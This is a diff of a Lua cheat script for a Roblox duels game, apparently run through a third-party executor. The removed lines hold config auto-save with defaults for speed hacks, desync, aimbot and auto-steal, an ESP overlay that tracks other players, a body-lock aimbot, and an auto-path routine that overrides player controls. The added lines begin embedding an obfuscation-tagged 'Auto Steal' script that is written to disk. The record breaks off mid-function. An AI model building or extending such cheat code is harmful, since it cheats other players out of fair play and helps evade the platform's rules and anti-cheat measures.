-            pushInput("tpHeight", _G._VynxAutoTPDownHeightTrigger)
-            pushInput("stealRadius", _G._VynxStealRadiusNormal)
-            pushInput("semiRadius", _G._VynxStealRadiusSemi)
-            pushSlider("aimbotSpeed", _G._VezyBatAimbotSpeed)
-            pushSlider("aimbotLagger", _G._VezyBatAimbotSpeedLagger)
-            pushSlider("mobileScale", _G._VynxMobileBtnScale and math.floor(_G._VynxMobileBtnScale * 100 + 0.5))
-            pushSlider("customFOV", _G._VezyCustomFOV)
-            pushSlider("stretchVal", _G._VynxStretchValue and math.floor(_G._VynxStretchValue * 100 + 0.5))
-            pushSlider("uiScale", _G._VexDuelsUIScale and math.floor(_G._VexDuelsUIScale * 100 + 0.5))
-            pushSlider("uiWidth", _G._VexDuelsUIWidth)
-            pushSlider("uiHeight", _G._VexDuelsUIHeight)
-            if _G._VexDuelsUIScale then tween(rootScale, { Scale = _G._VexDuelsUIScale }, FAST) end
-            _G._VexDuelsUIWidth, _G._VexDuelsUIHeight = WINDOW_WIDTH, WINDOW_HEIGHT
-            root.Size = UDim2.fromOffset(WINDOW_WIDTH, WINDOW_HEIGHT)
-        end)
-        _G._VexDuelsRefreshVisuals = function()
-            pcall(function()
-                local function pushInput(key, v) if Vex.inputs and Vex.inputs[key] and v ~= nil then Vex.inputs[key](v) end end
-                local function pushSlider(key, v) if Vex.sliders and Vex.sliders[key] and v ~= nil then Vex.sliders[key](v) end end
-                pushInput("normalSpeed", _G.NormalSpeed_Normal)
-                pushInput("carrySpeed", _G.NormalSpeed_Carry)
-                pushInput("laggerNormal", _G.LaggerSpeed_Normal)
-                pushInput("laggerCarry", _G.LaggerSpeed_Carry)
-                pushInput("desyncNormal", _G.DesyncSpeed_Normal)
-                pushInput("desyncCarry", _G.DesyncSpeed_Carry)
-                pushInput("lockRange", _G._VynxBodyLockRange)
-                pushInput("tpHeight", _G._VynxAutoTPDownHeightTrigger)
-                pushInput("stealRadius", _G._VynxStealRadiusNormal)
-                pushInput("semiRadius", _G._VynxStealRadiusSemi)
-                pushSlider("aimbotSpeed", _G._VezyBatAimbotSpeed)
-                pushSlider("aimbotLagger", _G._VezyBatAimbotSpeedLagger)
-                pushSlider("mobileScale", _G._VynxMobileBtnScale and math.floor(_G._VynxMobileBtnScale * 100 + 0.5))
-                pushSlider("customFOV", _G._VezyCustomFOV)
-                pushSlider("stretchVal", _G._VynxStretchValue and math.floor(_G._VynxStretchValue * 100 + 0.5))
-                pushSlider("uiScale", _G._VexDuelsUIScale and math.floor(_G._VexDuelsUIScale * 100 + 0.5))
-                pushSlider("uiWidth", _G._VexDuelsUIWidth)
-                pushSlider("uiHeight", _G._VexDuelsUIHeight)
-                pcall(function()
-                    applyThemePreset(_G._VexDuelsThemeName or "Default")
-                    Vex.applyAccentColors()
-                    Vex.setBackgroundEffect(_G._VexDuelsBgEffect or "None")
-                    if _G._VynxRefreshBgEffect then _G._VynxRefreshBgEffect() end
-                    if _G._VynxRefreshThemePreset then _G._VynxRefreshThemePreset() end
-                end)
-                if Vex.flips then
-                    local toggleGlobals = {
-                        antiDie = "_VynxAntiDie", antiFling = "_VynxAntiFling", safeMode = "_VynxSafeMode",
-                        kickWarn = "_VynxKickWarning", headless = "_VynxHeadless", customSkin = "_VynxCustomSkin",
-                        mirrorTP = "_VynxMirrorTPDown", camShake = "_VynxRemoveCamShake", bodyLock = "_VynxBodyLockOn",
-                        autoTPDown = "_VynxAutoTPDownEnabled", ragSteal = "_VynxRagdollSteal", autoSpeed = "_VynxAutoSpeedOn",
-                        autoBat = "_VezyBatAimbotOn", espMain = "_VynxESPOn",
-                    }
-                    for key, globalName in pairs(toggleGlobals) do
-                        if Vex.silent and Vex.silent[key] and _G[globalName] ~= nil then
-                            Vex.silent[key](_G[globalName] == true)
-                        end
-                    end
-                end
-            end)
-        end
-
-        task.delay(0.6, function()
-            pcall(function()
-                if _G.VezyApplyCustomSky and _G._VezyCustomSkyMode then
-                    _G.VezyApplyCustomSky(_G._VezyCustomSkyMode)
-                end
-                if _G._RaVeApplySelectedAnimation and _G._VynxAnimPack then
-                    _G._RaVeApplySelectedAnimation(_G._VynxAnimPack)
-                end
-                if _G._VezyDisplayMode == "FOV" and _G.VezyEnableFOV then _G.VezyEnableFOV()
-                elseif _G._VezyDisplayMode == "STRETCH" and _G._VynxEnableStretchRez then _G._VynxEnableStretchRez() end
-                if _G._VexDuelsRestorePanels then _G._VexDuelsRestorePanels(cfg.panels) end
-                if _G._VexDuelsRefreshPanelBtns then _G._VexDuelsRefreshPanelBtns() end
-            end)
-        end)
-    end
-
-    local lastJson = nil
-    local pending = false
-
-    _G._VexDuelsBootDone = false
-
-    local function writeNow()
-        if not canWrite then return end
-        if not _G._VexDuelsBootDone then return end
-        if _G._VexDuelsSettingsReset == true then return end
-        pending = false
-        local ok, json = pcall(function() return HttpService:JSONEncode(collect()) end)
-        if not ok or type(json) ~= "string" then return end
-        if json == lastJson then return end
-        lastJson = json
-        ensureFolder()
-        pcall(writefile, SAVE_FILE, json)
-    end
-
-    local function writeSoon()
-        if pending then return end
-        pending = true
-        task.delay(0.6, function()
-            if pending then writeNow() end
-        end)
-    end
-
-    _G.KRIXSaveNow        = writeSoon
-    _G.KRIXSaveNowInstant = writeNow
-    saveConfig            = writeSoon
-    _G._VexDuelsSaveNow      = writeNow
-    _G._VexDuelsCollectConfig = collect
-    _G._VexDuelsApplyConfig  = apply
-
-    local acc = 0
-    hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function(dt)
-        acc = acc + dt
-        if acc < 5 then return end
-        acc = 0
-        writeNow()
-    end))
-
-    pcall(function()
-        hubConnect(LP.AncestryChanged, function(_, parent)
-            if not parent then writeNow() end
-        end)
-    end)
-    pcall(function()
-        game:BindToClose(function() writeNow() end)
-    end)
-
-    _G._VexDuelsAutoSaveRuntime = {
-        Destroy = function()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsAutoSaveRuntime = nil
-        end,
-    }
-
-    local readPath = nil
-    if canRead then
-        local okA, hasNew = pcall(isfile, SAVE_FILE)
-        local okB, hasOld = pcall(isfile, OLD_FILE)
-        if okA and hasNew then readPath = SAVE_FILE
-        elseif okB and hasOld then readPath = OLD_FILE end
-    end
-    if readPath then
-        task.spawn(function()
-            local ok, raw = pcall(readfile, readPath)
-            if not ok or type(raw) ~= "string" then
-                task.wait(2); _G._VexDuelsBootDone = true
-                return
-            end
-            local ok2, cfg = pcall(function() return HttpService:JSONDecode(raw) end)
-            if not ok2 or type(cfg) ~= "table" then
-                task.wait(2); _G._VexDuelsBootDone = true
-                return
-            end
-            lastJson = (readPath == SAVE_FILE) and raw or nil  -- force first write into the cfg folder when migrating
-            task.wait(0.4)
-            pcall(apply, cfg)
-            task.wait(1.2)
-            pcall(function()
-                for name, lbl in pairs(KB) do
-                    local kc = Keybinds[name]
-                    if lbl and lbl.Parent then
-                        lbl.Text = _G._VexDuelsKeyName(kc)
-                    end
-                end
-            end)
-            _G._VexDuelsBootDone = true
-        end)
-    else
-        task.spawn(function()
-            task.wait(0.5)
-            local DEFAULT_CFG = {
-                version = 1,
-                globals = {
-                    _VynxSpeedMethod = "V1", _VynxAutoSpeedOn = false,
-                    NormalSpeed_Normal = 60, NormalSpeed_Carry = 29,
-                    LaggerSpeed_Normal = 50, LaggerSpeed_Carry = 25,
-                    DesyncSpeed_Normal = 65, DesyncSpeed_Carry = 33,
-                    _VynxAutoStealMode = "Normal", _VynxAutoGrabPause = 75, _VynxRagdollSteal = false,
-                    _VezyBatAimbotOn = false, _VezyBatAimbotMode = "new",
-                    _VezyBatAimbotSpeed = 58, _VezyBatAimbotSpeedLagger = 40,
-                    _VezyBatAimbotSpeedCustom = 58, _VexDuelsAimbotAutoSwing = true,
-                    _VynxMirrorTPDown = false,
-                    _VynxRemoveCamShake = false,
-                    _VezyJumpMode = "Hold", _VynxRagdollMode = "V2",
-                    _VynxDropType = "Jump Drop",
-                    _VynxAutoTPDownEnabled = false, _VynxAutoTPDownHeightTrigger = 20,
-                    _VynxBodyLockOn = false, _VynxBodyLockRange = 15,
-                    _VynxAnimPack = "Off",
-                    _VynxAntiDie = false, _VynxAntiFling = false, _VynxSafeMode = false, _VynxKickWarning = false,
-                    _AdaptAutoPlayMode = "Normal",
-                    _VezyCustomSkyMode = "Off", _VynxHeadless = false, _VynxKorblox = "Off",
-                    _VynxCustomSkin = false, _KawatanSkinColor = "1", _VlonEBodyType = "OFF",
-                    _VynxAuraESP = false, _VynxBoxedESP = false, _VynxShowTracker = false,
-                    _VynxAvatarESP = false, _VynxRagdollCountdown = false, _VynxESPOn = false,
-                    _VexDuelsIntroSong = "Song 2",
-                    _VynxInstaResetKey = nil,
-                },
-                enabled = {
-                    AutoSteal = false, InfiniteJump = false, AntiRagdoll = false,
-                    Optimizer = false, RemoveAccessories = false, Unwalk = false,
-                },
-                flags = {
-                    autoBat = false, autoSwing = false, batCounter = false,
-                    noCamCollision = false, medusaCounter = false,
-                    ultraMode = false, desync = false,
-                },
-                settings = { StealRadius = 62, AutoStealEnabled = false },
-                speed = { family = "normal", carry = false },
-            }
-            pcall(apply, DEFAULT_CFG)
-            task.wait(0.8)
-            _G._VexDuelsBootDone = true
-            writeNow()
-        end)
-    end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsAvatarESPRuntime and _G._VexDuelsAvatarESPRuntime.Destroy then
-        pcall(_G._VexDuelsAvatarESPRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local billboards = {}
-
-    local holder = Instance.new("ScreenGui")
-    holder.Name = "VexDuelsAvatarESP"
-    holder.ResetOnSpawn = false
-    holder.IgnoreGuiInset = true
-    holder.DisplayOrder = -999
-    pcall(function() holder.Parent = (gethui and gethui()) or game:GetService("CoreGui") end)
-    if not holder.Parent then holder.Parent = LP:WaitForChild("PlayerGui") end
-
-    local function accent()
-        return _G._VexDuelsAccent or _G._AdaptESPColor or Color3.fromRGB(46, 166, 255)
-    end
-
-    local function createAvatarBillboard(player)
-        if billboards[player] and billboards[player].Parent then return billboards[player] end
-
-        local billboardGui = Instance.new("BillboardGui")
-        billboardGui.Name = "AvatarRond_" .. player.Name
-        billboardGui.Size = UDim2.fromScale(1.9, 1.9)
-        billboardGui.StudsOffset = Vector3.new(3.4, 2.2, 0)
-        billboardGui.AlwaysOnTop = true
-        billboardGui.Enabled = false
-        billboardGui.Parent = holder
-
-        local frame = Instance.new("Frame")
-        frame.Size = UDim2.new(1, 0, 1, 0)
-        frame.BackgroundTransparency = 1
-        frame.Parent = billboardGui
-
-        local avatarFrame = Instance.new("Frame")
-        avatarFrame.Name = "Ring"
-        avatarFrame.AnchorPoint = Vector2.new(0.5, 0.5)
-        avatarFrame.Size = UDim2.fromScale(0.82, 0.82)
-        avatarFrame.Position = UDim2.fromScale(0.5, 0.5)
-        avatarFrame.BackgroundTransparency = 1
-        avatarFrame.BorderSizePixel = 0
-        avatarFrame.Parent = frame
-
-        local uiCorner = Instance.new("UICorner")
-        uiCorner.CornerRadius = UDim.new(1, 0)
-        uiCorner.Parent = avatarFrame
-
-        local stroke = Instance.new("UIStroke")
-        stroke.Color = accent()
-        stroke.Thickness = 2
-        stroke.Parent = avatarFrame
-
-        local avatarImage = Instance.new("ImageLabel")
-        avatarImage.Size = UDim2.new(1, 0, 1, 0)
-        avatarImage.BackgroundTransparency = 1
-        avatarImage.Image = "rbxthumb://type=AvatarHeadShot&id=" .. player.UserId .. "&w=48&h=48"
-        avatarImage.Parent = avatarFrame
-
-        local avatarCorner = Instance.new("UICorner")
-        avatarCorner.CornerRadius = UDim.new(1, 0)
-        avatarCorner.Parent = avatarImage
-
-        billboards[player] = billboardGui
-        return billboardGui
-    end
-
-    local function clearPlayer(player)
-        local bb = billboards[player]
-        if bb then pcall(function() bb:Destroy() end) end
-        billboards[player] = nil
-    end
-
-    hubConnect(Players.PlayerAdded, function(p)
-        if p ~= LP then pcall(createAvatarBillboard, p) end
-    end)
-    hubConnect(Players.PlayerRemoving, clearPlayer)
-
-    local AVA_BASE = 1.9
-    local AVA_NEAR = 24
-    local AVA_FAR  = 160
-    local AVA_MAX  = 1.9
-
-    hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-        local on = _G._VynxAvatarESP == true
-        local cam = workspace.CurrentCamera
-        local camPos = cam and cam.CFrame.Position
-        for _, player in ipairs(Players:GetPlayers()) do
-            if player ~= LP then
-                local bb = billboards[player]
-                if on and not bb then bb = createAvatarBillboard(player) end
-                if bb then
-                    local char = player.Character
-                    local root = char and char:FindFirstChild("HumanoidRootPart")
-                    local hum = char and char:FindFirstChildOfClass("Humanoid")
-                    if on and root and hum and hum.Health > 0 then
-                        bb.Adornee = root
-                        bb.Enabled = true
-                        if camPos then
-                            local dist = (camPos - root.Position).Magnitude
-                            local grow = math.clamp(dist / AVA_NEAR, 1, AVA_FAR / AVA_NEAR)
-                            grow = math.min(grow, AVA_MAX)
-                            bb.Size = UDim2.fromScale(AVA_BASE * grow, AVA_BASE * grow)
-                        end
-                    else
-                        bb.Enabled = false
-                    end
-                end
-            end
-        end
-    end))
-
-    local function setEnabled(on)
-        _G._VynxAvatarESP = on and true or false
-        if _G._VynxAvatarESP then
-            for _, p in ipairs(Players:GetPlayers()) do
-                if p ~= LP then pcall(createAvatarBillboard, p) end
-            end
-        else
-            for _, bb in pairs(billboards) do
-                if bb and bb.Parent then bb.Enabled = false end
-            end
-        end
-    end
-
-    _G._VexDuelsRefreshAvatarESPColor = function()
-        local col = accent()
-        for _, bb in pairs(billboards) do
-            if bb and bb.Parent then
-                local ring = bb:FindFirstChild("Ring", true)
-                local st = ring and ring:FindFirstChildOfClass("UIStroke")
-                if st then st.Color = col end
-            end
-        end
-    end
-
-    _G._VexDuelsSetAvatarESP = setEnabled
-    _G._VexDuelsAvatarESPRuntime = {
-        Destroy = function()
-            for _, bb in pairs(billboards) do pcall(function() bb:Destroy() end) end
-            billboards = {}
-            pcall(function() holder:Destroy() end)
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsAvatarESPRuntime = nil
-        end,
-    }
-
-    if _G._VynxAvatarESP then setEnabled(true) end
-end)()
 
-;(function()
+-- Auto-write Vis Auto Steal for loadstring
+pcall(function()
+	if writefile then
+ writefile("Zenonetop_Auto_Steal_Embedded.lua", [==[--[[
+ Auto Steal — full ZENONETOP logic V1 / Semi V1-V2 / V3
+]]
+if _G.__VisAutoStealRunning then
+	pcall(function()
+ -- allow re-exec
+	end)
+end
+_G.__VisAutoStealRunning = true
 
 local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
-local LocalPlayer = Players.LocalPlayer
-
-if _G._VexDuelsBodyLockRuntime and _G._VexDuelsBodyLockRuntime.Destroy then
-    pcall(_G._VexDuelsBodyLockRuntime.Destroy)
-end
-
-local BodyLock = {
-    Enabled = false,
-    PlayersOnly = true,
-    UseRange = true,
-    Range = tonumber(_G._VynxBodyLockRange) or 9,
-    TurnSpeed = 30,
-}
-_G._VexDuelsBodyLock = BodyLock
-
-local connection
-local charConn
-local character
-local rootPart
-local humanoid
-
-local function validTarget(targetHumanoid, targetRoot)
-    if not targetHumanoid or not targetRoot or targetHumanoid.Health <= 0 then
-        return false
-    end
-
-    if BodyLock.PlayersOnly then
-        local targetPlayer = Players:GetPlayerFromCharacter(targetHumanoid.Parent)
-        if not targetPlayer or targetPlayer == LocalPlayer then
-            return false
-        end
-    end
-
-    return true
-end
-
-local function getTarget()
-    BodyLock.Range = tonumber(_G._VynxBodyLockRange) or BodyLock.Range
-
-    for _, model in ipairs(workspace:GetChildren()) do
-        if model ~= character then
-            local targetRoot = model:FindFirstChild("HumanoidRootPart")
-            local targetHumanoid = model:FindFirstChildOfClass("Humanoid")
-
-            if validTarget(targetHumanoid, targetRoot) then
-                if BodyLock.UseRange and rootPart then
-                    local distance = (rootPart.Position - targetRoot.Position).Magnitude
-                    if distance <= BodyLock.Range then
-                        return targetRoot
-                    end
-                else
-                    return targetRoot
-                end
-            end
-        end
-    end
-
-    return nil
-end
-
-local function stop()
-    BodyLock.Enabled = false
-    _G._VynxBodyLockOn = false
-
-    if connection then
-        connection:Disconnect()
-        connection = nil
-    end
-
-    if rootPart then
-        rootPart.RotVelocity = Vector3.zero
-    end
-
-    if humanoid then
-        humanoid.AutoRotate = true
-    end
-end
-
-local function start()
-    BodyLock.Enabled = true
-    _G._VynxBodyLockOn = true
-
-    if connection then
-        connection:Disconnect()
-    end
-
-    connection = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-        if not BodyLock.Enabled
-            or not character
-            or not character.Parent
-            or not rootPart
-            or not humanoid then
-            return
-        end
-
-        local target = getTarget()
-        if not target then
-            rootPart.RotVelocity = Vector3.zero
-            humanoid.AutoRotate = true
-            return
-        end
-
-        humanoid.AutoRotate = false
-
-        local lookVector = rootPart.CFrame.LookVector
-        local currentDirection = Vector3.new(lookVector.X, 0, lookVector.Z)
-        local offset = target.Position - rootPart.Position
-        local targetDirection = Vector3.new(offset.X, 0, offset.Z)
-
-        if currentDirection.Magnitude <= 0.001 or targetDirection.Magnitude <= 0.001 then
-            return
-        end
-
-        currentDirection = currentDirection.Unit
-        targetDirection = targetDirection.Unit
-
-        local angle = math.acos(math.clamp(currentDirection:Dot(targetDirection), -1, 1))
-        local cross = currentDirection:Cross(targetDirection)
-        rootPart.RotVelocity = Vector3.new(0, cross.Y * angle * BodyLock.TurnSpeed, 0)
-    end))
-end
-
-local function setupCharacter(newCharacter)
-    character = newCharacter
-    rootPart = newCharacter:WaitForChild("HumanoidRootPart", 10)
-    humanoid = newCharacter:WaitForChild("Humanoid", 10)
-
-    if BodyLock.Enabled then
-        task.delay(0.3, start)
-    end
-end
-
-if LocalPlayer.Character then
-    task.spawn(setupCharacter, LocalPlayer.Character)
-end
-
-charConn = LocalPlayer.CharacterAdded:Connect(setupCharacter)
-
-BodyLock.Start = start
-BodyLock.Stop = stop
-BodyLock.Toggle = function(enabled)
-    if enabled == nil then
-        enabled = not BodyLock.Enabled
-    end
-
-    if enabled then
-        start()
-    else
-        stop()
-    end
-
-    if VisualSetters and VisualSetters.BodyLock then
-        pcall(VisualSetters.BodyLock, BodyLock.Enabled)
-    end
-    return BodyLock.Enabled
-end
-
-_G._VexDuelsStartBodyLock  = start
-_G._VexDuelsStopBodyLock   = stop
-_G._VexDuelsToggleBodyLock = BodyLock.Toggle
-
-_G._VexDuelsBodyLockRuntime = {
-    Destroy = function()
-        stop()
-        if charConn then pcall(function() charConn:Disconnect() end) end
-        charConn = nil
-        _G._VexDuelsBodyLockRuntime = nil
-    end,
-}
-
-if _G._VynxBodyLockOn then start() end
-end)()
-
-;(function()
-
-local LP = LocalPlayer
-local UIS = UserInputService
-
-if _G._VexDuelsAutoPathRuntime and _G._VexDuelsAutoPathRuntime.Destroy then
-    pcall(_G._VexDuelsAutoPathRuntime.Destroy)
-end
-
-local _conns = {}
-local function hubConnect(signal, handler)
-    local c = signal:Connect(handler)
-    _conns[#_conns + 1] = c
-    return c
-end
-
-local AP = { L = false, R = false, lRef = nil, rRef = nil }
-_G._AutoPath = AP
-
-_G._KawatanPathMode = (_G._KawatanPathMode == "AUTO PLAY") and "AUTO PLAY" or "NORMAL"
-
-local WAYPOINT_ORDER = {"L1", "LEND", "LFINAL", "R1", "REND", "RFINAL"}
-local WAYPOINT_DEFAULTS = {
-    L1     = Vector3.new(-474.92, -7.29,  94.61),
-    LEND   = Vector3.new(-481.07, -5.33,  94.88),
-    LFINAL = Vector3.new(-471.56, -6.83,   6.73),
-    R1     = Vector3.new(-474.75, -7.29,  25.36),
-    REND   = Vector3.new(-481.09, -5.33,  25.49),
-    RFINAL = Vector3.new(-470.93, -6.83, 113.65),
-}
-
-local NORMAL_L1 = Vector3.new(-476.48, -6.28, 92.73)
-local NORMAL_L2 = Vector3.new(-483.12, -4.95, 94.80)
-local NORMAL_R1 = Vector3.new(-476.16, -6.52, 25.62)
-local NORMAL_R2 = Vector3.new(-483.06, -5.03, 25.48)
-
-local function pathIsAutoPlay()
-    if _G._AdaptAutoPlayMode == "Auto Play" then _G._KawatanPathMode = "AUTO PLAY"
-    elseif _G._AdaptAutoPlayMode == "Normal" then _G._KawatanPathMode = "NORMAL" end
-    return _G._KawatanPathMode == "AUTO PLAY"
-end
-
-local function getHRP()
-    local char = LP.Character
-    return char and char:FindFirstChild("HumanoidRootPart")
-end
-local function getHum()
-    local char = LP.Character
-    return char and char:FindFirstChildOfClass("Humanoid")
-end
-local function flatTo(root, target)
-    return Vector3.new(target.X - root.Position.X, 0, target.Z - root.Position.Z)
-end
-
-local function speedPair()
-    local n, c = Spd.Values()
-    return tonumber(n) or 60, tonumber(c) or 29
-end
-local function autoRouteSpeed() local n = speedPair(); return n end
-local function forwardSpeed()   local n = speedPair(); return n end
-local function returnSpeed()    local _, c = speedPair(); return c end
-
-local function routeStep(target)
-    local character = LP.Character
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-    if not root or not humanoid or humanoid.Health <= 0 then return false, nil end
-    local offset = Vector3.new(target.X - root.Position.X, 0, target.Z - root.Position.Z)
-    if offset.Magnitude <= 1 then return true, root end
-    local direction = offset.Unit
-    local speed = autoRouteSpeed()
-    _G._RaVeLiveSpeed = {v = speed, t = os.clock()}
-    local velocity = root.AssemblyLinearVelocity
-    humanoid:Move(direction, false)
-    root.AssemblyLinearVelocity =
-        Vector3.new(direction.X * speed, velocity.Y, direction.Z * speed)
-    return false, root
-end
-
-local function tryAutoRouteSteal()
-    local hook = _G._RaVeTryAutoRouteSteal
-    if type(hook) == "function" then pcall(hook) end
-end
-
-local function clearAutoRouteMotion()
-    local character = LP.Character
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-    if humanoid then humanoid:Move(Vector3.zero, false) end
-    if root then
-        root.AssemblyLinearVelocity = Vector3.zero
-        root.AssemblyAngularVelocity = Vector3.zero
-    end
-end
-
-local WAYPOINT_FILE = "VexDuelsCFG/AutoPathWaypoints.json"
-pcall(function() if makefolder and isfolder and not isfolder("VexDuelsCFG") then makefolder("VexDuelsCFG") end end)
-do -- migrate the old root-level waypoint file once
-    pcall(function()
-        if isfile and isfile("KawatanAutoPathWaypoints.json") and not isfile(WAYPOINT_FILE) then
-            writefile(WAYPOINT_FILE, readfile("KawatanAutoPathWaypoints.json"))
-        end
-    end)
-end
-local Waypoints = {}
-for key, value in pairs(WAYPOINT_DEFAULTS) do Waypoints[key] = value end
-_G._KawatanAutoPathWaypoints = Waypoints
-
-local function saveWaypoints()
-    if not writefile then return end
-    local plain = {}
-    for _, key in ipairs(WAYPOINT_ORDER) do
-        local v = Waypoints[key]
-        plain[key] = {x = v.X, y = v.Y, z = v.Z}
-    end
-    local ok, json = pcall(function() return HttpService:JSONEncode(plain) end)
-    if ok then pcall(writefile, WAYPOINT_FILE, json) end
-end
-
-local function loadWaypoints()
-    if not (isfile and isfile(WAYPOINT_FILE)) then return end
-    local ok, data = pcall(readfile, WAYPOINT_FILE)
-    if not ok then return end
-    local ok2, saved = pcall(function() return HttpService:JSONDecode(data) end)
-    if not (ok2 and type(saved) == "table") then return end
-    for _, key in ipairs(WAYPOINT_ORDER) do
-        local entry = saved[key]
-        if type(entry) == "table" and tonumber(entry.x) and tonumber(entry.y) and tonumber(entry.z) then
-            Waypoints[key] = Vector3.new(tonumber(entry.x), tonumber(entry.y), tonumber(entry.z))
-        end
-    end
-end
-pcall(loadWaypoints)
-
-_G._KawatanAutoPathSetWaypoint = function(key, position)
-    if not Waypoints[key] then return false end
-    position = position or (getHRP() and getHRP().Position)
-    if not position then return false end
-    Waypoints[key] = position
-    saveWaypoints()
-    return true
-end
-_G._KawatanAutoPathResetWaypoints = function()
-    for key, value in pairs(WAYPOINT_DEFAULTS) do Waypoints[key] = value end
-    saveWaypoints()
-end
-
-local SPEED_MAX_ACCEL       = 1600
-local SPEED_DECEL_RESPONSE  = 24
-local SPEED_TURN_RESPONSE   = 34
-
-local speedLV, speedAttachment
-local smoothedVelocity    = Vector2.zero
-local lastTargetMagnitude = 0
-
-local function destroySpeedActuator()
-    if speedLV then
-        pcall(function()
-            speedLV.PlaneVelocity = Vector2.zero
-            speedLV.Enabled = false
-            speedLV:Destroy()
-        end)
-    end
-    if speedAttachment then pcall(function() speedAttachment:Destroy() end) end
-    speedLV, speedAttachment = nil, nil
-    smoothedVelocity = Vector2.zero
-    lastTargetMagnitude = 0
-end
-
-local function getSpeedActuator(root)
-    if not (root and root.Parent) then return nil end
-    if not (speedLV and speedLV.Parent == root) then
-        destroySpeedActuator()
-        speedAttachment = root:FindFirstChild("VilonPathAttachment")
-        if not (speedAttachment and speedAttachment:IsA("Attachment")) then
-            speedAttachment = Instance.new("Attachment")
-            speedAttachment.Name = "VilonPathAttachment"
-            speedAttachment.Parent = root
-        end
-        speedLV = root:FindFirstChild("VilonPathLinearVelocity")
-        if not (speedLV and speedLV:IsA("LinearVelocity")) then
-            speedLV = Instance.new("LinearVelocity")
-            speedLV.Name = "VilonPathLinearVelocity"
-            speedLV.Parent = root
-        end
-        speedLV.Attachment0 = speedAttachment
-        speedLV.RelativeTo = Enum.ActuatorRelativeTo.World
-        speedLV.VelocityConstraintMode = Enum.VelocityConstraintMode.Plane
-        speedLV.PrimaryTangentAxis = Vector3.new(1, 0, 0)
-        speedLV.SecondaryTangentAxis = Vector3.new(0, 0, 1)
-        speedLV.ForceLimitsEnabled = true
-        speedLV.ForceLimitMode = Enum.ForceLimitMode.PerAxis
-        speedLV.PlaneVelocity = Vector2.zero
-    end
-    local force = math.max(root.AssemblyMass, 1) * SPEED_MAX_ACCEL
-    speedLV.MaxPlanarAxesForce = Vector2.new(force, force)
-    return speedLV
-end
-
-local function driveTowards(root, humanoid, moveDir, speed, dt)
-    local lv = getSpeedActuator(root)
-    if not lv then return end
-    dt = math.clamp(dt or (1 / 60), 1 / 240, 1 / 30)
-    local target = Vector2.new(moveDir.X * speed, moveDir.Z * speed)
-    local magnitude = target.Magnitude
-    if magnitude > lastTargetMagnitude + 0.01
-        or (magnitude >= 0.01 and smoothedVelocity.Magnitude < 0.01) then
-        smoothedVelocity = target
-    else
-        local response = SPEED_DECEL_RESPONSE
-        if magnitude >= 0.01 and smoothedVelocity.Magnitude >= 0.01 then
-            response = smoothedVelocity.Unit:Dot(target.Unit) < 0.96
-                and SPEED_TURN_RESPONSE or SPEED_DECEL_RESPONSE
-        end
-        smoothedVelocity = smoothedVelocity:Lerp(target, 1 - math.exp(-response * dt))
-    end
-    lastTargetMagnitude = magnitude
-    _G._RaVeLiveSpeed = {v = speed, t = os.clock()}
-    pcall(function() humanoid:Move(Vector3.zero, false) end)
-    lv.Enabled = true
-    lv.PlaneVelocity = smoothedVelocity
-end
-
-local function haltMovement(root, humanoid)
-    smoothedVelocity = Vector2.zero
-    lastTargetMagnitude = 0
-    if humanoid then pcall(function() humanoid:Move(Vector3.zero, false) end) end
-    if speedLV and speedLV.Parent then
-        pcall(function()
-            speedLV.PlaneVelocity = Vector2.zero
-            speedLV.Enabled = false
-        end)
-    end
-end
-
-local movementLock = {
-    active = false, controls = nil, jumpConn = nil, watchdog = nil,
-    originalMoveFunction = nil, usedDisableFallback = false,
-}
-local function noopMove() end
-
-local function getPlayerControls()
-    local ok, controls = pcall(function()
-        local ps = LP:FindFirstChild("PlayerScripts")
-        local pm = ps and ps:FindFirstChild("PlayerModule")
-        if not pm then return nil end
-        return require(pm):GetControls()
-    end)
-    return ok and controls or nil
-end
-
-local function applyMoveLock(controls)
-    if not controls then return false end
-    if controls.moveFunction == nil then return false end
-    if controls.moveFunction ~= noopMove then
-        movementLock.originalMoveFunction = controls.moveFunction
-    end
-    controls.moveFunction = noopMove
-    return true
-end
-
-local function unlockMovement()
-    if not movementLock.active then return end
-    movementLock.active = false
-    if movementLock.jumpConn then
-        movementLock.jumpConn:Disconnect()
-        movementLock.jumpConn = nil
-    end
-    movementLock.watchdog = nil
-    local controls = movementLock.controls or getPlayerControls()
-    if controls then
-        pcall(function()
-            if controls.moveFunction == noopMove then
-                controls.moveFunction = movementLock.originalMoveFunction or LP.Move
-            end
-            if movementLock.usedDisableFallback then controls:Enable() end
-        end)
-    end
-    movementLock.originalMoveFunction = nil
-    movementLock.usedDisableFallback = false
-    movementLock.controls = nil
-end
-
-local function lockMovement()
-    if movementLock.active then return end
-    movementLock.active = true
-    movementLock.controls = getPlayerControls()
-    movementLock.usedDisableFallback = false
-
-    local ok = true
-    if movementLock.controls then
-        ok = false
-        pcall(function() ok = applyMoveLock(movementLock.controls) end)
-    end
-
-    if not ok then
-        movementLock.usedDisableFallback = true
-        if movementLock.controls then
-            pcall(function() movementLock.controls:Disable() end)
-        end
-        movementLock.jumpConn = UIS.JumpRequest:Connect(function()
-            if not movementLock.active then return end
-            local humanoid = getHum()
-            if humanoid and humanoid.Health > 0 then humanoid.Jump = true end
-        end)
-    end
-
-    local token = {}
-    movementLock.watchdog = token
-    task.spawn(function()
-        while movementLock.active and movementLock.watchdog == token do
-            if not (AP.L or AP.R) then unlockMovement() break end
-            local controls = movementLock.controls
-            if not controls then
-                controls = getPlayerControls()
-                movementLock.controls = controls
-            end
-            if controls then
-                pcall(function()
-                    if movementLock.usedDisableFallback then
-                        controls:Disable()
-                    else
-                        applyMoveLock(controls)
-                    end
-                end)
-            end
-            task.wait(0.2)
-        end
